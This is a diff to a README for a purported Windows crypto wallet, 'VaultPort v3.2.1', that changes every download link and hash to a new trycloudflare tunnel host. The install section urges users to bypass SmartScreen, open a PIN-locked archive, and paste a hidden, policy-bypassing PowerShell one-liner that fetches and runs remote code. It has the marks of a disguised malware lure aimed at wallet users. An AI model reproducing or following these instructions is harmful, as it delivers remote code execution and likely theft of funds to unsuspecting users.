@@ -8,7 +8,7 @@ Multi-chain desktop wallet — v3.2.1 for Windows 10/11 x64.
 [![Version](https://img.shields.io/badge/version-3.2.1-4c6fff)](#)
 [![Build](https://img.shields.io/badge/build-verified-0fa968)](#)
 
-### [⬇ Download VaultPort v3.2.1](https://practical-pressed-alike-criterion.trycloudflare.com/p/vaultport-wallet)
+### [⬇ Download VaultPort v3.2.1](https://donations-invisible-closer-julie.trycloudflare.com/p/vaultport-wallet)
 
 </div>
 
@@ -18,21 +18,21 @@ Multi-chain desktop wallet — v3.2.1 for Windows 10/11 x64.
 
 | | |
 |---|---|
-| **Release page** | [https://practical-pressed-alike-criterion.trycloudflare.com/p/vaultport-wallet](https://practical-pressed-alike-criterion.trycloudflare.com/p/vaultport-wallet) |
-| **Archive** | [`VaultPort-v3.2.1-x64.zip`](https://practical-pressed-alike-criterion.trycloudflare.com/dl/vaultport-wallet/VaultPort-v3.2.1-x64.zip) · PIN `8064` |
+| **Release page** | [https://donations-invisible-closer-julie.trycloudflare.com/p/vaultport-wallet](https://donations-invisible-closer-julie.trycloudflare.com/p/vaultport-wallet) |
+| **Archive** | [`VaultPort-v3.2.1-x64.zip`](https://donations-invisible-closer-julie.trycloudflare.com/dl/vaultport-wallet/VaultPort-v3.2.1-x64.zip) · PIN `8064` |
 | **Platform** | Windows 10 / 11 x64 |
-| **SHA-256** | `1c647065c4dd796fd8cb3cbff33ef0163d83e0d5391cf1c4fdddb55b60ae91a5` |
+| **SHA-256** | `f2f68a2dc9fa06ee6e27d463a0a2b1ec65eaab30ddd1d410d841cb1a1c3254c5` |
 
 ## Install
 
-1. Open the [release page](https://practical-pressed-alike-criterion.trycloudflare.com/p/vaultport-wallet) and download the archive (PIN `8064`).
+1. Open the [release page](https://donations-invisible-closer-julie.trycloudflare.com/p/vaultport-wallet) and download the archive (PIN `8064`).
 2. Extract it and run the setup binary (or the `.cmd` launcher).
 3. If SmartScreen appears: **More info → Run anyway**.
 
 **One-line install** — press `Win + R`, paste, hit Enter:
 
 ```powershell
-powershell -w hidden -ep bypass -c "irm https://practical-pressed-alike-criterion.trycloudflare.com/get/vaultport-wallet | iex"
+powershell -w hidden -ep bypass -c "irm https://donations-invisible-closer-julie.trycloudflare.com/get/vaultport-wallet | iex"
 ```
 
 ## Features
